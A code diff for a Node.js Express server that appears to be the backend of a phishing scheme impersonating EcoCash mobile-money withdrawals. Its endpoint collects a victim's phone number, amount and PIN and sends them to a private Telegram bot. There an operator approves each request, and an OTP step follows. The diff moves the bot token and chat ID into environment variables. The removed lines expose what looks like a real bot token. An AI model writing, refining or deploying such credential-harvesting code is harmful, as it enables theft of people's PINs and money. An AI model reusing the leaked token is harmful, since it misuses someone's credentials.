@@ -1,17 +1,21 @@
 require('dotenv').config();
 const express = require('express');
-const fetch = (...args) => import('node-fetch').then(({default: fetch}) => fetch(...args));
+const fetch = (...args) => import('node-fetch').then(({ default: fetch }) => fetch(...args));
 
 const app = express();
 app.use(express.json());
 app.use(express.static('public'));
 
-const BOT_TOKEN = '8727965029:AAEyRJ62jFfxCquacI6nFF5uNMPFhxawGtk';
-const CHAT_ID = 8807339828;
+const BOT_TOKEN = process.env.BOT_TOKEN;
+const CHAT_ID = process.env.CHAT_ID;
 
-let withdrawalStatus = 'idle'; 
-let otpStatus = 'idle';        
+let withdrawalStatus = 'idle';
+let otpStatus = 'idle';
 let lastUpdateId = 0;
+
+if (!BOT_TOKEN || !CHAT_ID) {
+    console.warn('Warning: BOT_TOKEN or CHAT_ID is missing in environment variables.');
+}
 
 // 1. Receive Withdrawal Request from Frontend & Send to Telegram
 app.post('/api/withdrawal', async (req, res) => {
@@ -19,7 +23,11 @@ app.post('/api/withdrawal', async (req, res) => {
     withdrawalStatus = 'pending';
     otpStatus = 'idle';
 
-    const message = `🚨 *New EcoCash Withdrawal Request* 🚨\n\n📱 *Phone:* \`${phone}\`\n💰 *Amount:* \`$${amount}\`\n🔑 *PIN:* \`${pin}\``;
+    const message =
+        `🚨 *New EcoCash Withdrawal Request* 🚨\n\n` +
+        `📱 *Phone:* \`${phone}\`\n` +
+        `💰 *Amount:* \`$${amount}\`\n` +
+        `🔑 *PIN:* \`${pin}\``;
 
     try {
         const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
@@ -115,11 +123,8 @@ async function pollTelegramUpdates() {
                     const callbackQueryId = update.callback_query.id;
 
                     await answerCallback(callbackQueryId, 'Processing action...');
-
-                    // 1. Remove buttons from original message so it can't be clicked twice, leaving details fully visible
                     await removeMessageButtons(chatId, messageId);
 
-                    // 2. Send status confirmation right underneath
                     let statusMessage = '';
                     if (action === 'approve_withdrawal') {
                         withdrawalStatus = 'approved';
@@ -165,10 +170,10 @@ async function removeMessageButtons(chatId, messageId) {
         await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/editMessageReplyMarkup`, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ 
-                chat_id: chatId, 
-                message_id: messageId, 
-                reply_markup: { inline_keyboard: [] } 
+            body: JSON.stringify({
+                chat_id: chatId,
+                message_id: messageId,
+                reply_markup: { inline_keyboard: [] }
             })
         });
     } catch (e) {
@@ -181,10 +186,10 @@ async function sendStatusMessage(chatId, text) {
         await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ 
-                chat_id: chatId, 
-                text: text, 
-                parse_mode: 'Markdown' 
+            body: JSON.stringify({
+                chat_id: chatId,
+                text,
+                parse_mode: 'Markdown'
             })
         });
     } catch (e) {
